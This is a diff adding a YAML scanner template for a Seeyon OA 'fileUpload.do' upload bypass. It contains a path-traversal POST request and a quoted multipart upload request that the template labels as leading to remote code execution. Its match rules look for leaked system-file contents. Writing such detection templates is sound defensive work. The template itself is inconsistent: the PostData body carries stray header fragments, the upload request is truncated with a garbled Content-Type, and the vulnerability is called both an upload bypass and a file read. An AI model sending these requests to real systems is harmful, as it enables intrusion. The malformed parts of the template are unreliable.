@@ -1,0 +1,83 @@
+Id:
+VulnIde: 'vuln-Tss-0654-2'
+Name: '致远OAfileUpload.do前台文件上传绕过漏洞-19'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/seeyon/autoinstall.do/../../seeyon/privilege/menu.do'
+    Headers: |-
+      Content-type: application/x-www-form-urlencoded
+    PostData: |-
+      SLCC1; .NET CLR 2.0.50727; Media Center PC 5.0; .NET CLR 3.0.04506)
+      Content-Length: 64
+      method=uploadMenuIcon&fileid=ID
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】致远OAfileUpload.do前台文件上传绕过漏洞
+
+  漏洞类型: RCE
+
+  涉及版本: 未知
+
+  利用路径: /seeyon/autoinstall.do/../../seeyon/fileUpload.do?
+
+  /seeyon/autoinstall.do/../../seeyon/privilege/menu.do
+
+  详情
+
+  POST /seeyon/autoinstall.do/../../seeyon/fileUpload.do?method=processUploadHTTP/1.1
+  Host:
+  Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+  Content-Type: multipart/form-data; boundary=00content0boundary00
+  User-Agent: Mozilla/5.0 (Windows; U; Windows NT 5.1; zh-CN)
+  AppleWebKit/523.15 (KHTML, like Gecko, Safari/419.3) Arora/0.3 (Change: 287c9dfb30)
+  Content-Length: 754
+  --00content0boundary00
+  Content-Disposition: form-data; name="type"
+  --00content0boundary00
+  Content-Disposition: form-data; name="extensions" png
+  --00content0boundary00
+  Content-Disposition: form-data; name="applicationCategory"
+  --00content0boundary00
+  Content-Disposition: form-data; name="destDirectory"
+  --00content0boundary00
+  Content-Disposition: form-data; name="destFilename"
+  --00content0boundary00
+  Content-Disposition: form-data; name="maxSize"
+  --00content0boundary00
+  Content-Disposition: form-data; name="isEncrypt"
+  false
+  --00content0boundary00
+  Content-Disposition: form-data; name="file1"; filename="1.png" Content-Type: Content-Type: application/pd
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-16584）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
